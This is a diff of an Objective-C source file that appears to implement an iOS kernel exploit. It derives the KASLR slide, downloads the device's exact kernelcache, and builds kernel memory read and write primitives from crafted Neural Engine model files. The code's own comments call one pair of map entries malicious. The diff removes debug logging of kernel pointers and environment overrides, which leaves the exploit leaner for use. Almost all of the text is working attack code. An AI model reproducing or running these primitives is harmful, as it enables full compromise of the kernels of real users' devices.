@@ -17,7 +17,6 @@
 #import <sys/mman.h>
 #import <sys/sysctl.h>
 #import <sys/time.h>
-#import <stdlib.h>
 #import <string.h>
 #import <unistd.h>
 
@@ -85,6 +84,7 @@ static const uint64_t kExactScratchEndOffset = 0x2fe8ULL;
 static const uint64_t kReversibleScratchOffset = 0x2810ULL;
 static const uint64_t kReversibleScratchSpan = 0x40ULL;
 static const uint64_t kKernelPageSize = 0x4000ULL;
+static const unsigned kKASLRDisclosureTimeoutSeconds = 60;
 static const NSUInteger kHostVMInfo64PrimeCalls = 16;
 static const NSUInteger kBulkReadWindowLimit = 262144;
 static const NSUInteger kBulkReadPollLimit = 524288;
@@ -237,11 +237,6 @@ static BOOL UsesComposedExactWrite(const KRWTargetProfile *profile) {
     return profile && profile->transientZeroWrite;
 }
 
-static NSString *ComposedExactWriteRoute(const KRWTargetProfile *profile) {
-    return profile && profile->zeroMapCount == 2 ?
-        @"h18_zero_max" : @"h12_zero_max";
-}
-
 static uint64_t ElapsedMilliseconds(uint64_t startTicks) {
     if (!startTicks) return 0;
     static mach_timebase_info_data_t timebase;
@@ -389,13 +384,7 @@ static NSString *CanonicalUUIDString(NSString *candidate) {
 static NSDictionary<NSString *, id> *CurrentBootBinding(void) {
     NSMutableDictionary<NSString *, id> *binding = [NSMutableDictionary dictionary];
     NSString *deviceSession = CanonicalUUIDString(SysctlString("kern.bootsessionuuid"));
-    NSString *hostSession = CanonicalUUIDString(
-        NSProcessInfo.processInfo.environment[@"KRW_BOOT_SESSION"]);
-    if (deviceSession && hostSession && ![deviceSession isEqualToString:hostSession]) {
-        return @{};
-    }
-    NSString *session = deviceSession ?: hostSession;
-    if (session) binding[@"boot_session"] = session;
+    if (deviceSession) binding[@"boot_session"] = deviceSession;
 
     struct timeval bootTime = {0};
     size_t size = sizeof(bootTime);
@@ -442,30 +431,6 @@ static BOOL ValidSlideFields(const KRWTargetProfile *profile,
                                    &expectedBase) &&
         slide && slide < 0x100000000ULL && !(slide & 0x3fff) &&
         base == expectedBase && imageSize == profile->imageSize;
-}
-
-static BOOL ParseUInt64(NSString *text, uint64_t *valueOut) {
-    if (![text isKindOfClass:NSString.class] || !text.length) return NO;
-    NSString *trimmed = [text stringByTrimmingCharactersInSet:
-        NSCharacterSet.whitespaceAndNewlineCharacterSet];
-    const char *utf8 = trimmed.UTF8String;
-    if (!utf8 || !*utf8) return NO;
-    errno = 0;
-    char *end = NULL;
-    unsigned long long value = strtoull(utf8, &end, 0);
-    if (errno || end == utf8 || *end != '\0') return NO;
-    if (valueOut) *valueOut = (uint64_t)value;
-    return YES;
-}
-
-static NSString *ArgumentValue(NSArray<NSString *> *arguments,
-                               NSString *prefix) {
-    for (NSString *argument in arguments) {
-        if ([argument hasPrefix:prefix]) {
-            return [argument substringFromIndex:prefix.length];
-        }
-    }
-    return nil;
 }
 
 static uint32_t Read32(NSData *data, NSUInteger offset) {
@@ -540,40 +505,16 @@ static BOOL PatchH12NativeReadCarrier(NSData *source,
     if (!H12NativeReadCarrierMatchesProfile(source, profile, layout)) {
         return NO;
     }
-    uint32_t planes[KRWHWXNativeReadMapCount] = {
-        profile->readSinkLowPlane, 251,
-        profile->readSinkHighPlane, 252,
-    };
     uint32_t assignments[KRWHWXNativeReadMapCount] = {
         (uint32_t)relay,
         (uint32_t)context,
         (uint32_t)(relay >> 32),
         (uint32_t)(context >> 32),
     };
-    NSArray<NSString *> *arguments = NSProcessInfo.processInfo.arguments;
-    BOOL isolateSink =
-        [arguments containsObject:@"--h12-read-isolate=sink"];
-    BOOL isolateContext =
-        [arguments containsObject:@"--h12-read-isolate=context"];
-    if (isolateSink && isolateContext) return NO;
-    if (isolateSink) {
-        planes[1] = 0;
-        planes[3] = 1;
-        assignments[1] = 0;
-        assignments[3] = 0;
-    } else if (isolateContext) {
-        planes[0] = 0;
-        planes[2] = 1;
-        assignments[0] = 0;
-        assignments[2] = 0;
-    }
     for (NSUInteger index = 0;
          index < KRWHWXNativeReadMapCount; ++index) {
         NSUInteger map = layout->mapFileOffsets[index];
-        if (!Write32(model, map + 0x64,
-                     planes[index]) ||
-            !Write32(model, map + 0x9c,
-                     assignments[index])) {
+        if (!Write32(model, map + 0x9c, assignments[index])) {
             return NO;
         }
     }
@@ -711,6 +652,33 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
         [left isEqualToData:right];
 }
 
+@interface KRWContext (PrimitiveDispatch)
+- (BOOL)aneReadAtAddress:(uint64_t)address
+                  output:(void *)output
+                    size:(size_t)size
+                   error:(NSError **)error;
+- (BOOL)aneWriteAtAddress:(uint64_t)address
+                   input:(const void *)input
+                    size:(size_t)size
+                   error:(NSError **)error;
+- (BOOL)bulkReadAtAddress:(uint64_t)address
+                   output:(void *)output
+                     size:(size_t)size
+                    error:(NSError **)error;
+- (BOOL)observedWriteBufferAtAddress:(uint64_t)address
+                               input:(const void *)input
+                                size:(size_t)size
+                               error:(NSError **)error;
+- (BOOL)socketCarrierReadAtAddress:(uint64_t)address
+                           output:(void *)output
+                             size:(size_t)size
+                            error:(NSError **)error;
+- (BOOL)socketCarrierWriteAtAddress:(uint64_t)address
+                              input:(const void *)input
+                               size:(size_t)size
+                              error:(NSError **)error;
+@end
+
 // These functions are the complete byte-range primitive selected during
 // initialization. KRWContext owns the selection until teardown. The caller
 // supplies a mapped kernel address and exactly `size` app-owned bytes. Each
@@ -721,22 +689,22 @@ typedef BOOL (*KRWWritePrimitive)(KRWContext *context, uint64_t address,
                                   const void *input, size_t size,
                                   NSError **error);
 
-static BOOL KRWModeledRead(KRWContext *context, uint64_t address,
-                           void *output, size_t size, NSError **error) {
+static BOOL KRWANERead(KRWContext *context, uint64_t address,
+                       void *output, size_t size, NSError **error) {
     return context.isBulkReadSessionActive ?
         [context bulkReadAtAddress:address output:output size:size
                              error:error] :
-        [context cleanReadAtAddress:address output:output size:size
-                              error:error];
+        [context aneReadAtAddress:address output:output size:size
+                            error:error];
 }
 
-static BOOL KRWModeledWrite(KRWContext *context, uint64_t address,
-                            const void *input, size_t size, NSError **error) {
+static BOOL KRWANEWrite(KRWContext *context, uint64_t address,
+                        const void *input, size_t size, NSError **error) {
     return context.isBulkReadSessionActive ?
         [context observedWriteBufferAtAddress:address input:input size:size
                                          error:error] :
-        [context cleanWriteAtAddress:address input:input size:size
-                               error:error];
+        [context aneWriteAtAddress:address input:input size:size
+                             error:error];
 }
 
 static BOOL KRWSocketRead(KRWContext *context, uint64_t address,
@@ -773,8 +741,6 @@ static BOOL KRWSocketWrite(KRWContext *context, uint64_t address,
     BOOL _zeroRedirectScratchReady;
     BOOL _readContextReady;
     uint64_t _readContextEnvelope;
-    BOOL _suppressLogging;
-    uint64_t _kaslrStartTicks;
     BOOL _bulkReadSessionActive;
     uint64_t _bulkReadControl;
     uint64_t _bulkReadOriginalData;
@@ -795,92 +761,56 @@ static BOOL KRWSocketWrite(KRWContext *context, uint64_t address,
     // belong to this KRW session and are released together at deinit.
     int _socketCarrierFDs[2];
     void *_socketCarrierPage;
-    uint64_t _socketCarrierAlias;
     uint64_t _socketCarrierSocket;
     uint64_t _socketCarrierSavedQueue[6];
     BOOL _socketCarrierActive;
     BOOL _socketCarrierQueueRestored;
     BOOL _socketCarrierANEStopped;
     BOOL _socketCarrierFaulted;
-    uint64_t _socketCarrierReadCalls;
-    uint64_t _socketCarrierWriteCalls;
 }
 @property(nonatomic, readwrite) uint64_t slide;
 @property(nonatomic, readwrite) uint64_t runtimeKernelBase;
 @property(nonatomic, readwrite) uint64_t scratchAddress;
 @property(nonatomic, readwrite, getter=isReady) BOOL ready;
 @property(nonatomic, readwrite, copy) NSString *lastError;
-- (void)recordAPIEvent:(NSString *)line;
+@property(nonatomic, readonly) size_t bulkReadWindowSize;
+@property(nonatomic, readonly) uint64_t reversibleScratchBase;
+@property(nonatomic, readonly) size_t reversibleScratchSize;
 - (void)emit:(NSString *)line;
-- (BOOL)teardownWithError:(NSError **)error;
-- (BOOL)cleanReadAtAddress:(uint64_t)address
-                    output:(void *)output
-                      size:(size_t)size
-                     error:(NSError **)error;
-- (BOOL)beginBulkReadSessionWithError:(NSError **)error;
 - (BOOL)setBulkReadDataPointer:(uint64_t)value
                     forceExact:(BOOL)forceExact
-                         phase:(NSString *)phase
                          error:(NSError **)error;
 - (BOOL)copyBulkReadAcknowledgedPointer:(uint64_t *)value
                                   error:(NSError **)error;
 - (BOOL)waitForBulkReadDataPointer:(uint64_t)value
-                             phase:(NSString *)phase
                              error:(NSError **)error;
 - (BOOL)waitForBulkReadValue:(uint64_t)value
                    atAddress:(uint64_t)address
-                       phase:(NSString *)phase
                        error:(NSError **)error;
-- (void)releaseObservedLoadResult:(nullable KRWModelLoadResult *)result
-                            phase:(NSString *)phase;
-- (BOOL)bulkReadAtAddress:(uint64_t)address
-                   output:(void *)output
-                     size:(size_t)size
-                    error:(NSError **)error;
-- (BOOL)observedWrite64AtAddress:(uint64_t)address
-                           value:(uint64_t)value
-                           error:(NSError **)error;
-- (BOOL)observedWriteBufferAtAddress:(uint64_t)address
-                               input:(const void *)input
-                                size:(size_t)size
-                               error:(NSError **)error;
-- (BOOL)endBulkReadSessionWithError:(NSError **)error;
+- (void)releaseObservedLoadResult:(nullable KRWModelLoadResult *)result;
 - (BOOL)performBulkReadSessionTeardownWithError:(NSError **)error;
-- (BOOL)isBulkReadSessionActive;
-- (BOOL)cleanWriteAtAddress:(uint64_t)address
-                      input:(const void *)input
-                       size:(size_t)size
-                      error:(NSError **)error;
-- (BOOL)readAtAddress:(uint64_t)address
-               output:(void *)output
-                 size:(size_t)size
-                error:(NSError **)error;
-- (BOOL)writeAtAddress:(uint64_t)address
-                 input:(const void *)input
-                  size:(size_t)size
-                 error:(NSError **)error;
 - (BOOL)zero64AtAddress:(uint64_t)address
              loadResult:(KRWModelLoadResult * _Nullable * _Nullable)loadResult
                   error:(NSError **)error;
-- (BOOL)bootstrapWrite64AtAddress:(uint64_t)address
+- (BOOL)write64MaxAtAddress:(uint64_t)address
+                       value:(uint64_t)value
+                       error:(NSError **)error;
+- (BOOL)composedWrite64AtAddress:(uint64_t)address
                             value:(uint64_t)value
                             error:(NSError **)error;
-- (BOOL)bootstrapWrite64AtAddress:(uint64_t)address
+- (BOOL)composedWrite64AtAddress:(uint64_t)address
                             value:(uint64_t)value
                    zeroLoadResult:(KRWModelLoadResult * _Nullable * _Nullable)zeroLoadResult
                     maxLoadResult:(KRWModelLoadResult * _Nullable * _Nullable)maxLoadResult
                             error:(NSError **)error;
-- (BOOL)write64MaxAtAddress:(uint64_t)address
-                       value:(uint64_t)value
-                  loadResult:(KRWModelLoadResult * _Nullable * _Nullable)loadResult
-                       error:(NSError **)error;
-- (BOOL)bootstrapRead64AtAddress:(uint64_t)address
+- (BOOL)aneRead64AtAddress:(uint64_t)address
                             value:(uint64_t *)value
                             error:(NSError **)error;
 - (BOOL)prepareExactWriteScratchWithError:(NSError **)error;
-- (BOOL)write64ExactAtAddress:(uint64_t)address
-                         value:(uint64_t)value
-                         error:(NSError **)error;
+- (BOOL)isStableSocketCarrierActive;
+- (BOOL)openStableSocketCarrierWithError:(NSError **)error;
+- (void)markStableSocketCarrierANEStopped;
+- (BOOL)closeStableSocketCarrierWithError:(NSError **)error;
 - (BOOL)installStableSocketCarrierWithError:(NSError **)error;
 @end
 
@@ -906,7 +836,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 
 #pragma mark - Lifecycle and profile
 
-- (instancetype)initWithLogger:(krw_log_block_t)logger {
+- (instancetype)initWithLogger:(krw_log_block_t _Nullable)logger {
     self = [super init];
     if (self) {
         _logger = [logger copy];
@@ -914,7 +844,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _socketCarrierFDs[1] = -1;
         _transport = [KRWTransport new];
         _lastError = @"";
-        _suppressLogging = NO;
     }
     return self;
 }
@@ -998,13 +927,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                            build:(NSString *)build {
     NSString *board = SysctlString("hw.target");
     if (!board.length) {
-        [self emit:@"KASLR KERNELCACHE download unavailable: hw.target is hidden"];
+        [self emit:@"KASLR kernelcache download unavailable: hw.target is hidden"];
         return NO;
     }
     NSString *os = [machine.lowercaseString hasPrefix:@"ipad"] ?
         @"iPadOS" : @"iOS";
     [self emit:[NSString stringWithFormat:
-        @"KASLR KERNELCACHE downloading exact %@/%@ image (board=%@)",
+        @"KASLR downloading exact %@/%@ kernelcache (board=%@)",
         machine, build, board]];
     [[NSFileManager defaultManager] removeItemAtURL:url error:nil];
     BOOL downloaded = grab_kernelcache_for(os, build, machine, board, url.path);
@@ -1012,13 +941,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     [url getResourceValue:&size forKey:NSURLFileSizeKey error:nil];
     if (!downloaded || size.unsignedLongLongValue < (1ULL << 20)) {
         [[NSFileManager defaultManager] removeItemAtURL:url error:nil];
-        [self emit:@"KASLR KERNELCACHE download failed"];
+        [self emit:@"KASLR kernelcache download failed"];
         return NO;
     }
     [url setResourceValue:@YES forKey:NSURLIsExcludedFromBackupKey error:nil];
     [self emit:[NSString stringWithFormat:
-        @"KASLR KERNELCACHE downloaded %llu bytes path=%@",
-        size.unsignedLongLongValue, url.path]];
+        @"KASLR kernelcache downloaded (%llu bytes)",
+        size.unsignedLongLongValue]];
     return YES;
 }
 
@@ -1029,7 +958,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
               build:(NSString *)build
             binding:(NSDictionary<NSString *, id> *)binding {
     if (!binding.count) {
-        [self emit:@"KASLR CACHE STORE skipped: no stable boot binding"];
+        [self emit:@"KASLR cache unavailable without a stable boot binding"];
         return;
     }
     NSMutableDictionary<NSString *, id> *record = [@{
@@ -1050,26 +979,15 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                      options:0
                        error:nil];
     BOOL durable = plist && DurableWriteData(url, plist);
-    [self emit:[NSString stringWithFormat:
-        @"KASLR CACHE STORE %@ path=%@", durable ? @"PASS" : @"FAIL", url.path]];
-}
-
-- (void)setSuppressLogging:(BOOL)suppress {
-    _suppressLogging = suppress;
+    [self emit:durable ? @"KASLR cache saved" : @"KASLR cache save failed"];
 }
 
 - (void)emit:(NSString *)line {
-    if (_suppressLogging) return;
     if (_logger) _logger(line ?: @"");
-}
-
-- (void)recordAPIEvent:(NSString *)line {
-    [self emit:line];
 }
 
 - (BOOL)fail:(NSString *)message code:(NSInteger)code error:(NSError **)error {
     self.lastError = message ?: @"unknown failure";
-    [self emit:[NSString stringWithFormat:@"FAIL %@", self.lastError]];
     if (error) {
         *error = [NSError errorWithDomain:KRWErrorDomain code:code
             userInfo:@{NSLocalizedDescriptionKey: self.lastError}];
@@ -1171,14 +1089,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _nativeReadLayoutReady = YES;
         memset(&_genericReadLayout, 0, sizeof(_genericReadLayout));
         _genericReadLayoutReady = NO;
-        [self emit:[NSString stringWithFormat:
-            @"HWX_LAYOUT native_read maps=0x%lx,0x%lx,0x%lx,0x%lx common_index=%lu capacity=%lu",
-            (unsigned long)_nativeReadLayout.mapFileOffsets[0],
-            (unsigned long)_nativeReadLayout.mapFileOffsets[1],
-            (unsigned long)_nativeReadLayout.mapFileOffsets[2],
-            (unsigned long)_nativeReadLayout.mapFileOffsets[3],
-            (unsigned long)_nativeReadLayout.commonInputIndex,
-            (unsigned long)_nativeReadLayout.vectorCapacityRecords]];
     } else {
         memset(&_nativeReadLayout, 0, sizeof(_nativeReadLayout));
         _nativeReadLayoutReady = NO;
@@ -1195,16 +1105,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                              code:10 error:error];
         }
         _genericReadLayoutReady = YES;
-        [self emit:[NSString stringWithFormat:
-            @"HWX_LAYOUT generic_read promoted=0x%lx,0x%lx common=0x%lx,0x%lx symbol=%u common_index=%lu capacity=%lu source_run=%lu",
-            (unsigned long)_genericReadLayout.promotedMapFileOffsets[0],
-            (unsigned long)_genericReadLayout.promotedMapFileOffsets[1],
-            (unsigned long)_genericReadLayout.commonMapFileOffsets[0],
-            (unsigned long)_genericReadLayout.commonMapFileOffsets[1],
-            _genericReadLayout.commonSymbol,
-            (unsigned long)_genericReadLayout.commonInputIndex,
-            (unsigned long)_genericReadLayout.vectorCapacityRecords,
-            (unsigned long)_genericReadLayout.sourceRunLength]];
     }
     layoutError = nil;
     if (!KRWHWXResolveZeroMapLayout(
@@ -1216,17 +1116,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                          code:10 error:error];
     }
     _zeroMapLayoutReady = YES;
-    NSMutableArray<NSString *> *zeroPairs = [NSMutableArray array];
-    for (NSUInteger index = 0; index < _zeroMapLayout.pairCount; ++index) {
-        [zeroPairs addObject:[NSString stringWithFormat:@"0x%lx/0x%lx",
-            (unsigned long)_zeroMapLayout.lowMapFileOffsets[index],
-            (unsigned long)_zeroMapLayout.highMapFileOffsets[index]]];
-    }
-    [self emit:[NSString stringWithFormat:@"HWX_LAYOUT zero maps=%@",
-        [zeroPairs componentsJoinedByString:@","]]];
-    [self emit:[NSString stringWithFormat:
-        @"templates verified (read/write_max/write_exact/zero64) hwx_subtype=%u",
-        _profile->hwxCPUSubtype]];
+    [self emit:@"KRW model templates verified"];
     return YES;
 }
 
@@ -1240,7 +1130,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             @"unsupported exact target %@/%@", machine, build]
                          code:11 error:error];
     }
-    [self emit:[NSString stringWithFormat:@"TARGET %@",
+    [self emit:[NSString stringWithFormat:@"KRW target: %@",
         KRWTargetProfileName(_profile)]];
     if (![self loadTemplates:error]) return NO;
 
@@ -1264,48 +1154,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         haveSlide = ValidSlideFields(_profile, slide, base, imageSize);
     }
     if (haveSlide) {
-        [self emit:[NSString stringWithFormat:
-            @"KASLR CACHE HIT slide=%@ base=%@", Hex64(slide), Hex64(base)]];
+        [self emit:@"KASLR cache accepted"];
     } else {
-        [self emit:@"KASLR CACHE MISS"];
-        NSString *seedText =
-            NSProcessInfo.processInfo.environment[@"KRW_SEED_SLIDE"];
-        BOOL requireSeed = [NSProcessInfo.processInfo.environment[
-            @"KRW_REQUIRE_SEED"] boolValue];
-        uint64_t seedSlide = 0;
-        uint64_t seedBase = 0;
-        // A host-provided seed is accepted only under the stronger same-boot
-        // session UUID binding; every other cache miss uses the disclosure.
-        BOOL seedCanBind = binding[@"boot_session"] != nil;
-        if (seedCanBind && ParseUInt64(seedText, &seedSlide) &&
-            !__builtin_add_overflow(_profile->staticKernelBase, seedSlide,
-                                    &seedBase) &&
-            ValidSlideFields(_profile, seedSlide, seedBase,
-                             _profile->imageSize)) {
-            slide = seedSlide;
-            base = seedBase;
-            imageSize = _profile->imageSize;
-            haveSlide = YES;
-            [self emit:[NSString stringWithFormat:
-                @"KASLR CACHE SEED accepted same-boot host slide=%@",
-                Hex64(slide)]];
-            [self storeSlide:slide base:base imageSize:imageSize
-                     machine:machine build:build binding:binding];
-        }
-        if (!haveSlide && requireSeed) {
-            return [self fail:
-                @"required same-boot slide seed rejected; disclosure was not run"
-                code:12 error:error];
-        }
+        [self emit:@"KASLR cache miss"];
     }
     if (!haveSlide) {
-        NSArray<NSString *> *arguments = NSProcessInfo.processInfo.arguments;
-        unsigned timeoutSeconds = 60;
-        uint64_t parsedTimeout = 0;
-        NSString *timeoutText = ArgumentValue(arguments, @"--kaslr-timeout=");
-        if (ParseUInt64(timeoutText, &parsedTimeout) && parsedTimeout > 0) {
-            timeoutSeconds = (unsigned)MIN(parsedTimeout, 600ULL);
-        }
+        const unsigned timeoutSeconds = kKASLRDisclosureTimeoutSeconds;
 
         NSString *kernelcachePath = self.bundledKernelcachePath;
         BOOL bundled = kernelcachePath.length != 0;
@@ -1313,9 +1167,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         BOOL preexistingCache = !bundled &&
             [NSFileManager.defaultManager fileExistsAtPath:cacheURL.path];
         if (bundled) {
-            [self emit:[NSString stringWithFormat:
-                @"KASLR KERNELCACHE using bundled exact-build image path=%@",
-                kernelcachePath]];
+            [self emit:@"KASLR using bundled exact-build kernelcache"];
         }
 
         KSLideStatus status = KSLideStatusError;
@@ -1332,28 +1184,23 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                      code:12 error:error];
                 }
                 kernelcachePath = cacheURL.path;
-                [self emit:[NSString stringWithFormat:
-                    @"KASLR KERNELCACHE cache %@ path=%@",
-                    preexistingCache ? @"HIT" : @"READY", kernelcachePath]];
+                [self emit:preexistingCache ?
+                    @"KASLR using cached exact-build kernelcache" :
+                    @"KASLR exact-build kernelcache ready"];
             }
 
             [self emit:[NSString stringWithFormat:
-                @"KASLR DISCLOSURE starting (profile=%@, timeout=%us)",
+                @"KASLR disclosure starting (profile=%@, timeout=%u seconds)",
                 KRWTargetProfileName(_profile), timeoutSeconds]];
-            _kaslrStartTicks = mach_absolute_time();
             status = kslide_resolve(kernelcachePath.fileSystemRepresentation,
                 writableDirectory.fileSystemRepresentation,
                 timeoutSeconds, KSLideLogToContext, (__bridge void *)self,
                 &result);
-            [self emit:[NSString stringWithFormat:
-                @"KASLR DISCLOSURE result=%d total_ms=%llu reason=%s",
-                status, ElapsedMilliseconds(_kaslrStartTicks),
-                kslide_last_reason()]];
             if (status != KSLideStatusKernelcacheUnavailable || bundled ||
                 !preexistingCache || attempt != 0) {
                 break;
             }
-            [self emit:@"KASLR KERNELCACHE cached image rejected; downloading a fresh copy"];
+            [self emit:@"KASLR cached kernelcache rejected; downloading a fresh copy"];
             [NSFileManager.defaultManager removeItemAtURL:cacheURL error:nil];
             preexistingCache = NO;
         }
@@ -1378,16 +1225,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                    build:build binding:binding];
         self.slide = slide;
         self.runtimeKernelBase = base;
-        [self emit:[NSString stringWithFormat:
-            @"KASLR RESOLVED slide=%@ base=%@; continuing into KRW setup",
-            Hex64(slide), Hex64(base)]];
+        [self emit:@"KASLR resolved; preparing kernel access"];
     }
 
     uint64_t scratch = 0;
-    uint64_t ringRuntime = 0;
     uint64_t staticScratchEnd = 0;
-    if (__builtin_add_overflow(_profile->traceRingBase, slide, &ringRuntime) ||
-        __builtin_add_overflow(_profile->scratchBase, slide, &scratch) ||
+    if (__builtin_add_overflow(_profile->scratchBase, slide, &scratch) ||
         __builtin_add_overflow(_profile->scratchBase, _profile->scratchSize,
                                &staticScratchEnd) ||
         !IsCanonicalKernelAddress(scratch) || _profile->scratchSize < 0x3000) {
@@ -1411,12 +1254,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     self.runtimeKernelBase = base;
     self.scratchAddress = scratch;
     self.ready = YES;
-    uint64_t runtimeTop = 0;
-    __builtin_add_overflow(base, imageSize, &runtimeTop);
-    [self emit:[NSString stringWithFormat:
-        @"KRW POINTERS static=%@ slide=%@ base=%@ top=%@ trace_ring=%@ scratch=%@",
-        Hex64(_profile->staticKernelBase), Hex64(slide), Hex64(base),
-        Hex64(runtimeTop), Hex64(ringRuntime), Hex64(scratch)]];
     const BOOL isH12 = UsesH12NativeReadCarrier(_profile);
     const BOOL usesComposedExact = UsesComposedExactWrite(_profile);
     if (usesComposedExact && !isH12) {
@@ -1424,9 +1261,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // carrier. It does not need the direct exact-write scratch graph.
         _exactScratchReady = YES;
         _exactDescriptorVectorNeedsRepair = NO;
-        [self emit:[NSString stringWithFormat:
-            @"EXACT_SCRATCH SKIP route=%@ transient_target_zero=1",
-            ComposedExactWriteRoute(_profile)]];
     } else {
         // The socket route needs this 82-field graph before its first read.
         // Publish those ordered writes once before carrier activation.
@@ -1435,9 +1269,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             return NO;
         }
     }
-    [self emit:[NSString stringWithFormat:
-        @"KASLR PASS slide=%@ base=%@ scratch=%@ exact_store=ready fixed_copyout_relay=ready",
-        Hex64(slide), Hex64(base), Hex64(scratch)]];
     return YES;
 }
 
@@ -1547,9 +1378,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if (!prepared) return NO;
 
     _zeroRedirectScratchReady = YES;
-    [self emit:[NSString stringWithFormat:
-        @"H18_ZERO_REDIRECT READY procedure=%@ vector=%@ descriptor=%@",
-        Hex64(procedure), Hex64(vector), Hex64(descriptor)]];
     return YES;
 }
 
@@ -1628,10 +1456,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         Write32(model, _zeroMapLayout.highMapFileOffsets[i] + 0x9c,
                 (uint32_t)(encoded >> 32));
     }
-    uint64_t operationStart = mach_absolute_time();
-    [self emit:[NSString stringWithFormat:@"zero64 begin target=%@", Hex64(address)]];
     KRWModelLoadResult *result = [_transport loadModelData:model
-        tag:[NSString stringWithFormat:@"zero-%016llx", address] error:error];
+        tag:@"zero" error:error];
     if (!result) return [self fail:@"zero64 transport failure" code:25 error:error];
     // The native H12 runtime graph is structurally complete, so the parser
     // returns a live program after processing the malicious PlanarMap pair.
@@ -1644,10 +1470,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if (!h12Completed &&
         ![self expectedFailResult:result op:@"zero64" error:error]) return NO;
     if (loadResult) *loadResult = result;
-    [self emit:[NSString stringWithFormat:
-        @"zero64 issued target=%@ transport=%@ elapsed_ms=%llu",
-        Hex64(address), h12Completed ? @"loaded" : @"post-store-reject",
-        ElapsedMilliseconds(operationStart)]];
     return YES;
 }
 
@@ -1709,18 +1531,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     Write32(model, valueOffset, (uint32_t)value);
     Write32(model, valueOffset + 8, (uint32_t)(value >> 32));
     Write64(model, 0x5158, 0);
-    uint64_t operationStart = mach_absolute_time();
-    if (!_suppressLogging) {
-        [self emit:[NSString stringWithFormat:@"write64_max begin target=%@ value=%@",
-            Hex64(address), Hex64(value)]];
-    }
-    // In quiet mode avoid every small-string allocation in this hot path: the
-    // exploit's own churn corrupts the app heap and these format strings are
-    // where it aborts (libmalloc free-block corruption in write64MaxAtAddress).
-    NSString *maxTag = _suppressLogging ? @"maxq" :
-        [NSString stringWithFormat:@"max-%016llx-%016llx", address, value];
     KRWModelLoadResult *result = [_transport loadModelData:model
-        tag:maxTag
+        tag:@"max"
         error:error];
     if (!result) return [self fail:@"write64_max transport failure" code:27 error:error];
     BOOL h18Completed = _profile->zeroMapCount == 2 &&
@@ -1729,25 +1541,18 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if (!h18Completed &&
         ![self expectedFailResult:result op:@"write64_max" error:error]) return NO;
     if (loadResult) *loadResult = result;
-    if (!_suppressLogging) {
-        [self emit:[NSString stringWithFormat:
-            @"write64_max issued target=%@ value=%@ transport=%@ elapsed_ms=%llu",
-            Hex64(address), Hex64(value),
-            h18Completed ? @"loaded" : @"post-store-reject",
-            ElapsedMilliseconds(operationStart)]];
-    }
     return YES;
 }
 
-- (BOOL)bootstrapWrite64AtAddress:(uint64_t)address
+- (BOOL)composedWrite64AtAddress:(uint64_t)address
                             value:(uint64_t)value
                             error:(NSError **)error {
-    return [self bootstrapWrite64AtAddress:address value:value
+    return [self composedWrite64AtAddress:address value:value
                             zeroLoadResult:NULL maxLoadResult:NULL
                                      error:error];
 }
 
-- (BOOL)bootstrapWrite64AtAddress:(uint64_t)address
+- (BOOL)composedWrite64AtAddress:(uint64_t)address
                             value:(uint64_t)value
                    zeroLoadResult:(KRWModelLoadResult * _Nullable * _Nullable)zeroLoadResult
                     maxLoadResult:(KRWModelLoadResult * _Nullable * _Nullable)maxLoadResult
@@ -1760,9 +1565,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if (value == 0) return YES;
     if (![self write64MaxAtAddress:address value:value
                         loadResult:maxLoadResult error:error]) return NO;
-    [self emit:[NSString stringWithFormat:
-        @"bootstrap_write64 composed disposable=%@ value=%@",
-        Hex64(address), Hex64(value)]];
     return YES;
 }
 
@@ -1774,7 +1576,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // The exact-write descriptor vector overlaps the read graph's aux and
     // envelope slots. Rebuild the read graph if this path is used later.
     _readContextReady = NO;
-    uint64_t scratchStart = mach_absolute_time();
     uint64_t scratchEnd = 0;
     uint64_t exactEnd = 0;
     uint64_t traceCounter = 0;
@@ -2006,20 +1807,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                       kExactDescriptorVectorOffset +
                           kExactBindVectorCapacity * sizeof(uint64_t),
               @"read repair slots are outside the exact descriptor vector");
-    [self emit:[NSString stringWithFormat:
-        @"EXACT_SCRATCH PLAN base=%@ context=%@ procedure=%@ vector=%@ writes=%lu end=%@",
-        Hex64(base), Hex64(context), Hex64(procedure), Hex64(descriptorVector),
-        (unsigned long)count, Hex64(exactEnd)]];
     // Keep trace traffic bounded even when scratch is now outside the ring.
     // H12's linker-padding scratch does not overlap that trace and its native
     // zero graph is transient, so do not touch the unrelated counter here.
     if (!h12NaturalZero &&
         ![self zero64AtAddress:traceCounter error:error]) return NO;
-    [self emit:[NSString stringWithFormat:
-        @"EXACT_SCRATCH TRACE_RESET counter=%@ skipped=%d",
-        Hex64(traceCounter), h12NaturalZero]];
     for (NSUInteger i = 0; i < count; ++i) {
-        uint64_t fieldStart = mach_absolute_time();
         // The exact H12 scratch is loader-zeroed anonymous padding. Preserve
         // every required zero instead of invoking the successful native zero
         // graph, which later republishes parser residue. Values 1 and 10 are
@@ -2033,46 +1826,19 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             fieldWritten = smallH12Scalar ?
                 [self write64MaxAtAddress:writes[i].address
                                     value:writes[i].value error:error] :
-                [self bootstrapWrite64AtAddress:writes[i].address
+                [self composedWrite64AtAddress:writes[i].address
                                           value:writes[i].value error:error];
         }
